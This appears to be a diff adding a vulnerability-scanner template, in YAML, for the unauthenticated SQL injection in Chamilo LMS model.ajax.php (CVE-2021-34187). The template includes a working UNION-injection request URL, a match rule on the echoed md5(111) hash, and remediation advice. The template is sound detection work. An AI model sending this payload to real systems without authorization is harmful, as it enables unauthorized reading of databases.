@@ -1,0 +1,53 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv4-chamilo-modelajax-sqli
+CVEId: "CVE-2021-34187"
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: "/main/inc/ajax/model.ajax.php?a=get_sessions_tracking&work_id=1&rows=0&page=1&sidx=0&sord=test&_search=1&searchField=1))and(1)%20UNION%20ALL%20SELECT%20CONCAT((select+md5(111))),NULL,NULL,NULL--%20-)and((1=&searchOper=n"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "searchField 参数直接拼入 SQL，UNION 注入回显 md5(111) 固定值"
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: "698d51a19d8a121ce581499d7b701668"
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 88
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: '8.6'
+Fingerprint: ''
+Lang: [php]
+Tags: [sqli]
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: "Chamilo LMS model.ajax.php SQL注入（UNION 回显）"
+    Description: |
+      Chamilo LMS /main/inc/ajax/model.ajax.php 的 searchField 参数未过滤即拼入 SQL 查询（CVE-2021-34187），无需登录即可通过 UNION 注入读取数据库数据。
+      判定依据：注入 select md5(111) 后响应体回显固定值 698d51a19d8a121ce581499d7b701668，该 32 位哈希不可能出现在正常业务响应中，命中即证明 SQL 语句被注入执行，误报率极低。
+    Solution: |
+      升级 Chamilo 至 1.11.16 及以上版本；对 searchField 等参数做白名单校验与参数化查询。
+  en:
+    Name: "Chamilo LMS model.ajax.php SQL Injection (UNION Echo)"
+    Description: |
+      The searchField parameter of /main/inc/ajax/model.ajax.php in Chamilo LMS is concatenated into SQL without sanitization (CVE-2021-34187); no auth is required to UNION-inject and read database data.
+      Detection: injecting select md5(111) makes the response echo the fixed value 698d51a19d8a121ce581499d7b701668 — a 32-bit hash that cannot appear in normal responses, so a hit proves injection with minimal false positives.
+    Solution: |
+      Upgrade to Chamilo 1.11.16+; validate parameters with whitelists and use prepared statements.
